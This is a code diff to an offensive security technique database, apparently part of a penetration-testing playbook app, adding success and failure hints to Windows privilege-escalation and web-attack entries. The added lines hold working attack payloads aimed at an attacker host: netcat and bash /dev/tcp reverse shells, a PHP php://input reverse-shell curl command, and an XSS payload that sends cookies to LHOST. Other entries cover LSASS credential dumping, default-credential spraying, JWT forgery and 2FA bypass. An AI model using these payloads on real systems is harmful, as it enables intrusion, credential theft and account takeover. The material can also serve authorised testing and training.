       "On Kali, parse the dump with `pypykatz lsa minidump lsass.dmp`."
     ],
+    "ifSuccess": "LSASS dumped! Extracted cleartext passwords and Kerberos tickets.",
+    "ifFailure": "Windows Defender or PPL (Protected Process Light) blocking LSASS access. Use Task Manager GUI dump or Nanodump.",
     "references": [
       "https://lolbas-project.github.io/"
     ],
     "category": "privesc",
     "playbookId": "win-priv-groups",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    }
   },
   {
     "id": "win-server-operators-service",
@@ -15074,12 +15968,19 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Put spaces after `binPath=` (e.g. `binPath= \"...\"`)."
     ],
+    "ifSuccess": "User added to Administrators! Open new shell with administrative privileges.",
+    "ifFailure": "Service disabled. Try alternate services like `Fax`, `Spooler`, or `WerSvc`.",
     "references": [
       "https://lolbas-project.github.io/"
     ],
     "category": "privesc",
     "playbookId": "win-priv-groups",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    }
   },
   {
     "id": "win-privs-triage",
@@ -15101,6 +16002,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Ignoring `SeImpersonatePrivilege`; service accounts like `iis apppool\\...` or `LOCAL SERVICE` almost always have it enabled."
     ],
+    "ifSuccess": "`SeImpersonatePrivilege` is Enabled! Proceed directly to GodPotato / SweetPotato exploit.",
+    "ifFailure": "Token not present. Proceed to service and registry inspection.",
     "references": [
       "https://lolbas-project.github.io/"
     ],
@@ -15111,7 +16014,12 @@ export const TECHNIQUES: Technique[] = [
     ],
     "category": "privesc",
     "playbookId": "windows-privesc",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    }
   },
   {
     "id": "win-godpotato-exploit",
@@ -15133,6 +16041,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Target OS version determines potato flavor: Windows 10/Server 2019+ use `GodPotato`, older use `JuicyPotato`."
     ],
+    "ifSuccess": "Elevated to SYSTEM! Execute reverse shell: `GodPotato-NET4.exe -cmd \"nc.exe {{LHOST|10.10.14.2}} 4444 -e cmd.exe\"`",
+    "ifFailure": "Potato blocked. Check Unquoted Service Paths.",
     "references": [
       "https://lolbas-project.github.io/"
     ],
@@ -15143,7 +16053,12 @@ export const TECHNIQUES: Technique[] = [
     ],
     "category": "privesc",
     "playbookId": "windows-privesc",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    }
   },
   {
     "id": "win-unquoted-services",
@@ -15163,6 +16078,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Path must contain spaces (e.g. `Program Files`) without surrounding quotation marks."
     ],
+    "ifSuccess": "Unquoted path found! Drop payload at `C:\\Program Files\\Custom.exe` and restart service.",
+    "ifFailure": "No unquoted paths. Check AlwaysInstallElevated registry keys.",
     "references": [
       "https://lolbas-project.github.io/"
     ],
@@ -15173,7 +16090,12 @@ export const TECHNIQUES: Technique[] = [
     ],
     "category": "privesc",
     "playbookId": "windows-privesc",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    }
   },
   {
     "id": "win-always-install-elevated",
@@ -15193,6 +16115,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Must be enabled in BOTH `HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer` AND `HKCU\\...`."
     ],
+    "ifSuccess": "SYSTEM reverse shell received on Kali listener!",
+    "ifFailure": "AlwaysInstallElevated not enabled. Check SAM registry backup dumps.",
     "references": [
       "https://lolbas-project.github.io/"
     ],
@@ -15203,7 +16127,12 @@ export const TECHNIQUES: Technique[] = [
     ],
     "category": "privesc",
     "playbookId": "windows-privesc",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    }
   },
   {
     "id": "api-kiterunner-fuzzing",
@@ -15222,6 +16151,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Always test alternate API prefixes like /api, /rest, /graphql, /v1, /v2, /internal/api."
     ],
+    "ifSuccess": "API endpoints or Swagger documentation identified! Review API definitions for authentication schemas.",
+    "ifFailure": "No common routes discovered. Inspect client-side JavaScript files for hidden API paths.",
     "references": [
       "https://github.com/assetnote/kiterunner",
       "https://portswigger.net/web-security/api-testing"
@@ -15256,6 +16187,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Try common GraphQL endpoints if /graphql fails: /api/graphql, /v1/graphql, /query, /api."
     ],
+    "ifSuccess": "Schema dump obtained! Analyze types and mutations for unauthorized actions (e.g. deleteUser, updateRole).",
+    "ifFailure": "Introspection disabled by configuration. Try field suggestion fuzzing with clairvoyance or inql.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/graphql"
     ],
@@ -15290,6 +16223,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "When testing alg: none, try none, None, NONE, and nOnE with empty signature trailing dot (header.payload.)."
     ],
+    "ifSuccess": "Signature bypassed or HMAC key cracked! Forge token with role admin, is_admin true.",
+    "ifFailure": "Server strictly verifies RS256/ES256 signatures. Check JWKS injection or key confusion attacks.",
     "references": [
       "https://github.com/ticarpi/jwt_tool",
       "https://portswigger.net/web-security/jwt"
@@ -15324,6 +16259,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "If integer IDs are rejected, test GUIDs, email addresses, or base64 decoded parameters."
     ],
+    "ifSuccess": "Unauthorized access to other users data confirmed (BOLA)!",
+    "ifFailure": "Endpoint enforces strict ownership checks. Test PUT/DELETE methods for mutation bypasses.",
     "references": [
       "https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/"
     ],
@@ -15357,6 +16294,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "For best results with sub-millisecond precision, use Burp Suite Turbo Intruder single-packet attack."
     ],
+    "ifSuccess": "Race condition validated! Balances or limits bypassed via simultaneous requests.",
+    "ifFailure": "Backend implements atomic database transactions (SELECT FOR UPDATE) or distributed locks.",
     "references": [
       "https://portswigger.net/web-security/race-conditions"
     ],
@@ -15387,6 +16326,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "If rate limiting is enforced per IP, try headers X-Forwarded-For: 127.0.0.1 or rotate IP addresses."
     ],
+    "ifSuccess": "2FA bypassed! Full account takeover completed without user authenticator device.",
+    "ifFailure": "Rate limiting blocks after 5 attempts. Test for response manipulation in Burp Proxy.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/2fa-bypass"
     ],
@@ -15417,6 +16358,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Test array parameters, negative quantities (quantity -1), and currency mismatches."
     ],
+    "ifSuccess": "Server trusted client-side pricing or accepted negative numbers!",
+    "ifFailure": "Price verified against server database. Test coupon stacking logic.",
     "references": [
       "https://portswigger.net/web-security/logic-flaws"
     ],
@@ -15448,6 +16391,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Ensure you test authenticated endpoints where private PII or API tokens are returned."
     ],
+    "ifSuccess": "Critical CORS misconfiguration found! Host exploit PoC on attacker server to exfiltrate user data.",
+    "ifFailure": "Origin strictly whitelisted. Test prefix/suffix bypasses.",
     "references": [
       "https://portswigger.net/web-security/cors"
     ],
@@ -15478,6 +16423,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "If endpoint accepts JSON, test if content-type can be relaxed or if CORS preflight is bypassed (text/plain or multipart)."
     ],
+    "ifSuccess": "Target account email or password modified upon victim visiting attacker page!",
+    "ifFailure": "Protected by CSRF tokens or SameSite=Lax.",
     "references": [
       "https://portswigger.net/web-security/csrf"
     ],
@@ -15509,6 +16456,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Use wss:// for TLS encrypted WebSocket endpoints."
     ],
+    "ifSuccess": "WebSocket connection established with arbitrary Origin! Steal real-time notifications or chat transcripts.",
+    "ifFailure": "Server rejected connection due to mismatched Origin header or missing CSRF token in handshake query.",
     "references": [
       "https://portswigger.net/web-security/websockets/cross-site-websocket-hijacking"
     ],
@@ -15540,6 +16489,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Free WPScan API tokens provide CVE descriptions. Without a token, only public component detection runs."
     ],
+    "ifSuccess": "Vulnerable plugin or user list found! Search Exploit-DB or spray passwords (`wpscan --passwords rockyou.txt`).",
+    "ifFailure": "WordPress not detected or XML-RPC blocked.",
     "references": [
       "https://github.com/wpscanteam/wpscan"
     ],
@@ -15572,6 +16523,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Tomcat manager requires `manager-gui` or `manager-script` role."
     ],
+    "ifSuccess": "Reverse shell deployed! Trigger with `curl http://{{TARGET}}:{{PORT|8080}}/shell/` with a netcat listener running on port 4444.",
+    "ifFailure": "Tomcat manager credentials invalid. Password spray `/manager/html` with `tomcat`, `admin`, `role1`, `root`.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/tomcat"
     ],
@@ -15605,6 +16558,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "In `/actuator/env`, passwords are masked with `******`. Download `/actuator/heapdump` to recover the unmasked plaintext strings."
     ],
+    "ifSuccess": "Database credentials or application secrets recovered!",
+    "ifFailure": "Actuators protected or disabled (`management.endpoints.web.exposure.include=none`).",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/spring-actuators"
     ],
@@ -15638,6 +16593,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Requires CSRF crumb header if CSRF protection is enabled (`curl -s -u admin:password 'http://target:8080/crumbIssuer/api/json'`)."
     ],
+    "ifSuccess": "Remote command execution achieved! Spawn reverse shell using Groovy socket wrapper.",
+    "ifFailure": "Jenkins requires administrative authentication or script console disabled.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/jenkins"
     ],
@@ -15671,6 +16628,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not URL-encoding delimiters: `;` is `%3B`, `&` is `%26`, `|` is `%7C`, space is `%20` or `+`."
     ],
+    "ifSuccess": "Direct command injection confirmed! Proceed to reverse shell execution.",
+    "ifFailure": "Input sanitized. Test space bypasses with `${IFS}`.",
     "references": [
       "https://portswigger.net/web-security/os-command-injection"
     ],
@@ -15703,6 +16662,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "On Windows machines, use `%ProgramFiles:~10,1%` or redirection operators (`type<file.txt`) instead of `${IFS}`."
     ],
+    "ifSuccess": "Space filter bypassed! Use `${IFS}` to structure reverse shell payload.",
+    "ifFailure": "Character filter active. Use Base64 pipe execution.",
     "references": [
       "https://portswigger.net/web-security/os-command-injection"
     ],
@@ -15735,6 +16696,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Starting command before launching your netcat listener: `nc -lvnp 4444`."
     ],
+    "ifSuccess": "Interactive reverse shell received on Kali! Stabilize TTY shell.",
+    "ifFailure": "Outbound TCP connection blocked. Try HTTP/DNS out-of-band reverse shell.",
     "references": [
       "https://portswigger.net/web-security/os-command-injection"
     ],
@@ -15769,6 +16732,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not using `--plugins-detection aggressive` if passive mode misses custom plugins."
     ],
+    "ifSuccess": "Vulnerable plugin found! Search Exploit-DB for public Metasploit/Python exploit.",
+    "ifFailure": "No vulnerable plugins. Try password bruteforce on `xmlrpc.php` or `wp-login.php`.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/wordpress"
     ],
@@ -15802,6 +16767,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Test default Tomcat credentials: `tomcat:s3cret`, `admin:admin`, `tomcat:tomcat`, `admin:password`."
     ],
+    "ifSuccess": "Java reverse shell spawned on Kali listener! Stabilize shell.",
+    "ifFailure": "Manager access denied (403/401). Check AJP port 8009 (Ghostcat CVE-2020-1938).",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/tomcat"
     ],
@@ -15836,6 +16803,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "To spawn a reverse shell, execute: `String host=\"{{LHOST|10.10.14.2}}\";int port=4444;Process p=new ProcessBuilder(\"/bin/bash\",\"-i\").redirectErrorStream(true).start();...`."
     ],
+    "ifSuccess": "Command executed! Spawn interactive reverse shell.",
+    "ifFailure": "Script console restricted. Check for unauthenticated CLI / CVE-2024-23897.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/jenkins"
     ],
@@ -15868,6 +16837,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Ensure target endpoint is an executable `.cgi` or `.sh` script inside `/cgi-bin/`."
     ],
+    "ifSuccess": "Shellshock RCE confirmed! Trigger reverse shell: `/bin/bash -i >& /dev/tcp/{{LHOST|10.10.14.2}}/4444 0>&1`.",
+    "ifFailure": "CGI script not vulnerable or bash patched. Check other web endpoints.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/cgi"
     ],
@@ -15901,6 +16872,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Filter default 404 response sizes or words with -fs or -fw to eliminate false positives."
     ],
+    "ifSuccess": "Hidden panels, backups, or endpoints found! Proceed to inspect sensitive assets.",
+    "ifFailure": "WAF blocking rate. Reduce rate (-p 0.1) or switch to Feroxbuster.",
     "references": [
       "https://github.com/ffuf/ffuf"
     ],
@@ -15932,6 +16905,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "You MUST filter the default response size (-fs) or word count (-fw) representing the default catch-all page."
     ],
+    "ifSuccess": "Discovered valid virtual host! Add to /etc/hosts and scan web application.",
+    "ifFailure": "No virtual hosts detected. Ensure testing both HTTP and HTTPS.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web#vhost-discovery"
     ],
@@ -15963,6 +16938,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Test JSON parameter mode (-m JSON) on API routes."
     ],
+    "ifSuccess": "Hidden parameters found! Test for LFI, Command Injection, or SQL Injection.",
+    "ifFailure": "No parameters found on entry script. Test individual discovered sub-paths.",
     "references": [
       "https://github.com/s0md3v/Arjun"
     ],
@@ -15994,6 +16971,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not testing URL-encoded bypasses (`..%2f..%2f`) or double encoding (`%252e%252e%252f`)."
     ],
+    "ifSuccess": "LFI confirmed! Read user accounts, source code, and configuration files.",
+    "ifFailure": "Blocked or not vulnerable. Test PHP base64 filter wrapper.",
     "references": [
       "https://github.com/swisskyrepo/PayloadsAllTheThings",
       "https://portswigger.net/web-security"
@@ -16029,6 +17008,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Including the `.php` extension in resource parameter if the application automatically appends `.php`."
     ],
+    "ifSuccess": "Source code recovered! Inspect for hardcoded database passwords, API keys, and admin credentials.",
+    "ifFailure": "Filter wrapper blocked. Test Apache access log poisoning.",
     "references": [
       "https://github.com/swisskyrepo/PayloadsAllTheThings"
     ],
@@ -16061,6 +17042,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Requires `allow_url_include` to be enabled in `php.ini`."
     ],
+    "ifSuccess": "Direct RCE achieved! Spawn reverse shell: `curl -X POST --data \"<?php system('bash -i >& /dev/tcp/{{LHOST|10.10.14.2}}/4444 0>&1'); ?>\" \"{{TARGET_URL}}/index.php?page=php://input\"`",
+    "ifFailure": "php://input refused. Test Apache/Nginx log poisoning.",
     "references": [
       "https://github.com/swisskyrepo/PayloadsAllTheThings"
     ],
@@ -16093,6 +17076,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Using browser URL bar to inject PHP code; browsers URL-encode `<` and `>`, breaking PHP execution. Use `nc` or `curl`."
     ],
+    "ifSuccess": "Log poisoned and command executed! Spawn reverse shell with parameter `&c=...`.",
+    "ifFailure": "Log file not readable by www-data. Check SSH auth log `/var/log/auth.log` poisoning.",
     "references": [
       "https://github.com/swisskyrepo/PayloadsAllTheThings"
     ],
@@ -16127,6 +17112,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not inspecting raw HTTP response headers for internal framework details (e.g. `X-Powered-By`)."
     ],
+    "ifSuccess": "Identified web stack! Check for known CVEs for the specific CMS/framework versions.",
+    "ifFailure": "Generic response. Proceed to directory and virtual host discovery.",
     "references": [
       "https://portswigger.net/web-security",
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web"
@@ -16169,6 +17156,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not fuzzing file extensions (`-e .php,.txt,.bak,.json`); hidden backup files are high-value targets."
     ],
+    "ifSuccess": "Discovered hidden paths! Browse to discovered endpoints and inspect source code.",
+    "ifFailure": "No directories found. Test alternative wordlists (e.g. `common.txt` or `directory-list-2.3-medium.txt`).",
     "references": [
       "https://portswigger.net/web-security"
     ],
@@ -16208,6 +17197,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Forgetting to add newly discovered virtual hosts to `/etc/hosts` on your attacking machine."
     ],
+    "ifSuccess": "Virtual host found! Add to `/etc/hosts` and scan the newly mapped application.",
+    "ifFailure": "No virtual hosts configured. Proceed to parameter fuzzing and web vulnerability testing.",
     "references": [
       "https://portswigger.net/web-security"
     ],
@@ -16248,6 +17239,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Testing only GET requests; some parameters are only processed via POST body."
     ],
+    "ifSuccess": "Input parameter found! Test for LFI (`?page=`), Command Injection (`?cmd=`), and SQLi (`?id=`).",
+    "ifFailure": "No parameters found. Inspect JavaScript source files for client-side API endpoints.",
     "references": [
       "https://portswigger.net/web-security"
     ],
@@ -16287,6 +17280,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not testing comment variations for different database engines: MySQL (`-- -`, `#`), MSSQL (`--`), SQLite (`--`)."
     ],
+    "ifSuccess": "Bypassed authentication! Use session cookie in browser to access admin dashboard.",
+    "ifFailure": "Login failed. Try manual UNION-based SQLi discovery.",
     "references": [
       "https://portswigger.net/web-security/sql-injection"
     ],
@@ -16319,6 +17314,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Column indexing is 1-based; if ORDER BY 5 errors but ORDER BY 4 succeeds, you have 4 columns."
     ],
+    "ifSuccess": "Column count identified! Proceed to UNION SELECT banner and credential dumping.",
+    "ifFailure": "No error returned. Test boolean-based blind or time-based blind SQLi.",
     "references": [
       "https://portswigger.net/web-security/sql-injection"
     ],
@@ -16352,6 +17349,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not passing session cookies with `--cookie` when scanning authenticated endpoints."
     ],
+    "ifSuccess": "Database dumped! Extract password hashes and crack with Hashcat.",
+    "ifFailure": "WAF blocking SQLMap requests. Add `--tamper=space2comment,between` flags.",
     "references": [
       "https://portswigger.net/web-security/sql-injection"
     ],
@@ -16385,6 +17384,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Requires writable directory permission in webroot or database administrative privileges."
     ],
+    "ifSuccess": "Operating system shell spawned! Proceed to privilege escalation.",
+    "ifFailure": "File write permission denied. Manually inspect extracted database credentials.",
     "references": [
       "https://portswigger.net/web-security/sql-injection"
     ],
@@ -16417,6 +17418,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "If `<script>` tags are stripped, use image event handler: `<img src=x onerror=\"fetch('http://{{LHOST}}:8000/?c='+document.cookie)\">`."
     ],
+    "ifSuccess": "Session cookie captured! Import cookie into browser to hijack administrator account.",
+    "ifFailure": "Cookie has `HttpOnly` flag. Try keylogger payload or form credential phishing.",
     "references": [
       "https://portswigger.net/web-security/cross-site-scripting"
     ],
@@ -16449,6 +17452,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "On Windows targets, query `file:///c:/windows/system32/drivers/etc/hosts`."
     ],
+    "ifSuccess": "System files disclosed! Read application source code and credentials.",
+    "ifFailure": "Response does not reflect entity value. Test Blind Out-of-Band XXE.",
     "references": [
       "https://portswigger.net/web-security/xxe"
     ],
